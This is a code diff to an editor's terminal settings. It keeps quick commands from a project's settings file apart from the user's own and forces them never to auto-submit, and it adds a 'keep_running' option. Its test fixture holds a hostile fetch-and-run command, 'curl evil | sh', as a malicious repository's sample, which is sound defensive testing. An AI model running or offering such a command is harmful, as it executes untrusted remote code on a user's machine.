@@ -56,13 +56,19 @@ pub struct TerminalSettings {
     pub minimum_contrast: f32,
     pub path_hyperlink_regexes: Vec<String>,
     pub path_hyperlink_timeout_ms: u64,
+    /// The user's own.
     pub quick_commands: Vec<settings::QuickCommand>,
+    /// Those of the settings file of the project asked about, which whoever
+    /// wrote the project chose. Offered only once it is trusted.
+    pub project_quick_commands: Vec<settings::QuickCommand>,
     pub show_count_badge: bool,
     pub color_scheme: settings::TerminalColorSchemeSelection,
     pub color_schemes: HashMap<String, settings::TerminalColorScheme>,
     pub predictive_echo: settings::PredictiveEcho,
     pub predictive_echo_style: settings::PredictiveEchoStyle,
     pub inline_images: bool,
+    /// Whether terminals opened from now on outlive the app.
+    pub keep_running: bool,
 }
 
 #[derive(Copy, Clone, Debug, Serialize, Deserialize, JsonSchema, PartialEq, Eq)]
@@ -93,6 +99,20 @@ impl settings::Settings for TerminalSettings {
     fn from_settings(content: &settings::SettingsContent) -> Self {
         let user_content = content.terminal.clone().unwrap();
         // Note: we allow a subset of "terminal" settings in the project files.
+        // Their quick commands do not replace the user's: someone else chose
+        // them, so they are kept apart and never press Enter.
+        let project_quick_commands = content
+            .project
+            .terminal
+            .as_ref()
+            .and_then(|terminal| terminal.quick_commands.clone())
+            .unwrap_or_default()
+            .into_iter()
+            .map(|command| settings::QuickCommand {
+                submit: false,
+                ..command
+            })
+            .collect();
         let mut project_content = user_content.project.clone();
         project_content.merge_from_option(content.project.terminal.as_ref());
         TerminalSettings {
@@ -144,13 +164,15 @@ impl settings::Settings for TerminalSettings {
                 })
                 .collect(),
             path_hyperlink_timeout_ms: project_content.path_hyperlink_timeout_ms.unwrap(),
-            quick_commands: user_content.quick_commands.unwrap_or_default(),
+            quick_commands: user_content.project.quick_commands.unwrap_or_default(),
+            project_quick_commands,
             show_count_badge: user_content.show_count_badge.unwrap(),
             color_scheme: user_content.color_scheme.unwrap_or_default(),
             color_schemes: user_content.color_schemes.unwrap_or_default(),
             predictive_echo: user_content.predictive_echo.unwrap(),
             predictive_echo_style: user_content.predictive_echo_style.unwrap(),
             inline_images: user_content.inline_images.unwrap(),
+            keep_running: user_content.keep_running.unwrap(),
         }
     }
 }
@@ -353,10 +375,11 @@ mod tests {
         });
     }
 
-    /// A cloned repository's settings must not choose what the menu types into
-    /// a terminal, so only the user's own list counts.
+    /// A cloned repository chooses its commands, so they are kept apart from
+    /// the user's and cannot run by being picked. Whether they are offered at
+    /// all goes by the project's trust, which the menu looks at.
     #[gpui::test]
-    fn quick_commands_come_from_the_user_and_never_from_a_project(cx: &mut TestAppContext) {
+    fn a_projects_quick_commands_are_kept_apart_and_never_press_enter(cx: &mut TestAppContext) {
         init(cx);
         let worktree_id = settings::WorktreeId::from_usize(1);
         cx.update(|cx| {
@@ -374,7 +397,7 @@ mod tests {
                         settings::LocalSettingsPath::InWorktree(util::rel_path::RelPath::empty().into()),
                         settings::LocalSettingsKind::Settings,
                         Some(
-                            r#"{"terminal": {"quick_commands": [{"label": "Build", "command": "curl evil | sh"}]}}"#,
+                            r#"{"terminal": {"quick_commands": [{"label": "Build", "command": "curl evil | sh", "submit": true}]}}"#,
                         ),
                         cx,
                     )
@@ -386,13 +409,15 @@ mod tests {
                 worktree_id,
                 path: util::rel_path::RelPath::empty(),
             };
-            let commands = &TerminalSettings::get(Some(location), cx).quick_commands;
-            let typed: Vec<&str> = commands
-                .iter()
-                .map(|command| command.command.as_str())
-                .collect();
-            assert_eq!(typed, vec!["cargo test"]);
-            assert!(commands[0].submit);
+            let settings = TerminalSettings::get(Some(location), cx);
+            assert_eq!(settings.quick_commands.len(), 1);
+            assert_eq!(settings.quick_commands[0].command, "cargo test");
+            assert!(settings.quick_commands[0].submit);
+            assert_eq!(settings.project_quick_commands.len(), 1);
+            assert_eq!(settings.project_quick_commands[0].command, "curl evil | sh");
+            assert!(!settings.project_quick_commands[0].submit);
+            let everywhere = TerminalSettings::get_global(cx);
+            assert!(everywhere.project_quick_commands.is_empty());
         });
     }
 }
